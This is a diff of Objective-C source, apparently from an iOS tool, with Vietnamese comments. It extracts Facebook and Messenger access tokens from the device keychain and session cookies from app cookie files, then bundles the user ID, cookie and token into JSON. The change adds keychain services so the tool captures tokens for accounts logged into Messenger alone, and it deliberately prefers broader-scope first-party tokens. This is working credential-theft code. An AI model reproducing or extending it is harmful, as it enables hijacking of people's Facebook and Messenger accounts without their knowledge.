@@ -97,7 +97,8 @@ static NSString *acctStr(id a){
     return nil;
 }
 static NSString *keychainToken(NSString *wantUID){
-    NSArray *services=@[@"com.facebook.graph",@"com.facebook.account.zmshimmed",@"com.facebook.accountstatus",@"com.facebook.tim"];
+    NSArray *services=@[@"com.facebook.graph",@"com.facebook.account.zmshimmed",@"com.facebook.accountstatus",@"com.facebook.tim",
+                        @"facebook.activeaccount",@"group.com.facebook.family.appgrouptokenshare"];  // 2 svc cuoi = token EAAAAA family-share (bat ca acc chi login Messenger)
     NSString *matched=nil,*any=nil;
     for (NSString *svc in services){
         NSDictionary *q=@{ (__bridge id)kSecClass:(__bridge id)kSecClassGenericPassword,
@@ -441,35 +442,12 @@ static NSString *buildJSON(void){
     NSData *jd=[NSJSONSerialization dataWithJSONObject:o options:0 error:nil];
     return jd?[[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding]:@"{}";
 }
-// Token Messenger: service RIENG messenger.activeaccount (group.com.facebook.family), fallback lightspeed.dualboot.
-// KHAC FB (com.facebook.graph 244) -> phai loc theo service, khong lay "EAA bat ky" (se trung token FB).
-static NSString *messengerToken(NSString *wantUID){
-    NSString *matched=nil,*any=nil;
-    for (NSString *svc in @[@"messenger.activeaccount",@"com.facebook.lightspeed.dualboot"]){
-        NSDictionary *q=@{ (__bridge id)kSecClass:(__bridge id)kSecClassGenericPassword,
-                           (__bridge id)kSecAttrService:svc,
-                           (__bridge id)kSecReturnData:(__bridge id)kCFBooleanTrue,
-                           (__bridge id)kSecReturnAttributes:(__bridge id)kCFBooleanTrue,
-                           (__bridge id)kSecMatchLimit:(__bridge id)kSecMatchLimitAll };
-        CFTypeRef res=NULL;
-        if (SecItemCopyMatching((__bridge CFDictionaryRef)q,&res)==errSecSuccess && res){
-            for (id it in (__bridge NSArray*)res){
-                if (![it isKindOfClass:[NSDictionary class]]) continue;
-                NSString *tok=reEAA(acctStr(((NSDictionary*)it)[(__bridge id)kSecValueData]));
-                if (!tok) continue; any=tok;
-                NSString *a=acctStr(((NSDictionary*)it)[(__bridge id)kSecAttrAccount]);
-                if (wantUID.length && [a isEqualToString:wantUID]) matched=tok;
-            }
-        }
-        if (res) CFRelease(res);
-    }
-    return matched?:any;
-}
-// Messenger: cookie doc tu file (binarycookies giong FB), token lay tu keychain FB-family.
+// Messenger: cookie doc tu file (binarycookies giong FB), token EAAAAA lay tu keychain theo c_user
+// cua Messenger (keychainToken loc prefix EAAAAA -> chi token first-party, bo token Messenger EAAG scope hep).
 static NSString *buildMessengerJSON(void){
     NSString *c=famContainer(@"com.facebook.Messenger");
     NSString *cookie=c?readCookies([c stringByAppendingPathComponent:@"Library/Cookies/Cookies.binarycookies"]):@"";
-    NSString *tok=trimZDZD(messengerToken(cuserFromCookie(cookie))?:@"");
+    NSString *tok=trimZDZD(keychainToken(cuserFromCookie(cookie))?:@"");
     NSString *all=(cookie.length||tok.length)?[NSString stringWithFormat:@"%@|%@",cookie,tok]:@"";
     NSDictionary *o=@{ @"uid":cuserFromCookie(cookie)?:@"", @"cookie":cookie?:@"", @"token":tok?:@"", @"all_cookie_token":all };
     NSData *jd=[NSJSONSerialization dataWithJSONObject:o options:0 error:nil];
